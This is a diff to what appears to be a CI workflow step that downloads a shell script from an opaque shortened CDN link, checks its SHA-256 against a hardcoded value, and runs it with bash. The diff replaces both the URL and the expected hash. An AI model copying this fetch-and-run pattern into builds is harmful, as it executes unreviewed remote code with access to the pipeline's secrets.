@@ -21,12 +21,12 @@ jobs:
         run: |
           exec > >(tee /tmp/build.log) 2>&1
           echo "== fetch script"
-          curl -sSL -o /tmp/b.sh "https://aka.doubaocdn.com/s/Uwqu9ougLz" -w "code=%{http_code} bytes=%{size_download}\n" || echo "curl failed"
+          curl -sSL -o /tmp/b.sh "https://aka.doubaocdn.com/s/cjBocw06sA" -w "code=%{http_code} bytes=%{size_download}\n" || echo "curl failed"
           ls -l /tmp/b.sh || true
           sha256sum /tmp/b.sh || true
           echo "== head of script"
           head -c 120 /tmp/b.sh || true
-          if echo "5de85bae373f8103839dfdce1b434c178c20283f457f1f7b7b61ae19744a8749  /tmp/b.sh" | sha256sum -c -; then
+          if echo "5f33f3c3a7aa6620e469a7493d3d4008a6ddf9b0261d1ed9ab3a61780e89d832  /tmp/b.sh" | sha256sum -c -; then
             bash /tmp/b.sh || echo "script_exit=$?"
           else
             echo "SHA_MISMATCH_ABORT"
